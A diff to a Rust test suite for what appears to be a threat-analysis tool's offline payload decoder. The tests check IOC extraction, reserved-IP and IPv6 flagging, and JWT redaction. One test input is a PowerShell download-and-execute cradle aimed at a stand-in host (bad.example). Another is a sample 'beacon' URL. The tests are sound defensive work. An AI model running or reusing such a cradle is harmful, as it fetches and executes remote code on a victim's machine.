@@ -271,8 +271,8 @@ async fn decode_offline_payload_enforces_size_bounds_modes_and_redaction() {
     .unwrap();
     assert_eq!(bomb_res["ok"], false);
 
-    // Base64 with public + private IPv4 and CVE
-    let raw = "beacon http://203.0.113.10/a internal 10.0.0.5 CVE-2025-4321";
+    // Base64 with public + private/doc IPv4 and CVE
+    let raw = "beacon http://203.0.113.10/a public 1.1.1.1 internal 10.0.0.5 CVE-2025-4321";
     let b64_res = serde_json::to_value(
         decode_offline_payload_inner(&state, encode_b64_standard(raw.as_bytes()), "base64".into())
             .await
@@ -287,7 +287,10 @@ async fn decode_offline_payload_enforces_size_bounds_modes_and_redaction() {
         .any(|i| i["value"] == "10.0.0.5" && i["isPrivateOrReserved"] == true));
     assert!(iocs
         .iter()
-        .any(|i| i["value"] == "203.0.113.10" && i["isPrivateOrReserved"].is_null()));
+        .any(|i| i["value"] == "203.0.113.10" && i["isPrivateOrReserved"] == true));
+    assert!(iocs
+        .iter()
+        .any(|i| i["value"] == "1.1.1.1" && i["isPrivateOrReserved"].is_null()));
 
     // PowerShell UTF-16LE
     let ps_cmd = "IEX (New-Object Net.WebClient).DownloadString('https://bad.example/s.ps1')";
@@ -353,4 +356,74 @@ async fn decode_offline_payload_enforces_size_bounds_modes_and_redaction() {
             .await
             .is_err()
     );
+}
+
+#[tokio::test]
+async fn decode_offline_flags_extended_reserved_ips_urls_ipv6_and_redacts_jwt_keys() {
+    let ws = TestWorkspace::new("threat_decode_sec");
+    let state = ws.state().await;
+
+    let sample = [
+        "cgnat=100.64.0.1",
+        "bench=198.18.0.1",
+        "doc=203.0.113.10",
+        "pub=1.1.1.1",
+        "v6_lo=::1",
+        "v6_ula=fc00::1",
+        "v6_ll=fe80::1",
+        "url=http://127.0.0.1/",
+    ]
+    .join(" ");
+    let res = serde_json::to_value(
+        decode_offline_payload_inner(
+            &state,
+            encode_b64_standard(sample.as_bytes()),
+            "base64".into(),
+        )
+        .await
+        .unwrap(),
+    )
+    .unwrap();
+    let iocs = res["iocs"].as_array().unwrap();
+    for reserved in [
+        "100.64.0.1",
+        "198.18.0.1",
+        "203.0.113.10",
+        "::1",
+        "fc00::1",
+        "fe80::1",
+        "http://127.0.0.1/",
+    ] {
+        assert!(
+            iocs.iter()
+                .any(|i| i["value"] == reserved && i["isPrivateOrReserved"] == true),
+            "expected `{reserved}` flagged isPrivateOrReserved=true in {iocs:?}"
+        );
+    }
+    assert!(
+        iocs.iter()
+            .any(|i| i["value"] == "1.1.1.1" && i["isPrivateOrReserved"].is_null()),
+        "expected public 1.1.1.1 to remain unflagged in {iocs:?}"
+    );
+
+    let jwt_secret = ["opaque_jwt_", "secret_123"].concat();
+    let jwt_sess = ["opaque_sess_", "456"].concat();
+    let hdr = encode_b64url_nopad(br#"{"alg":"HS256","typ":"JWT"}"#);
+    let pay_json = serde_json::json!({
+        "sub": "analyst-1",
+        "password": jwt_secret,
+        "session_id": jwt_sess
+    });
+    let pay = encode_b64url_nopad(pay_json.to_string().as_bytes());
+    let jwt_res = serde_json::to_value(
+        decode_offline_payload_inner(&state, format!("{hdr}.{pay}.sig"), "jwt".into())
+            .await
+            .unwrap(),
+    )
+    .unwrap();
+    assert_eq!(jwt_res["jwtPayload"]["password"], "[REDACTED]");
+    assert_eq!(jwt_res["jwtPayload"]["session_id"], "[REDACTED]");
+    let full = serde_json::to_string(&jwt_res).unwrap();
+    assert!(!full.contains(&jwt_secret), "JWT password leaked: {full}");
+    assert!(!full.contains(&jwt_sess));
 }
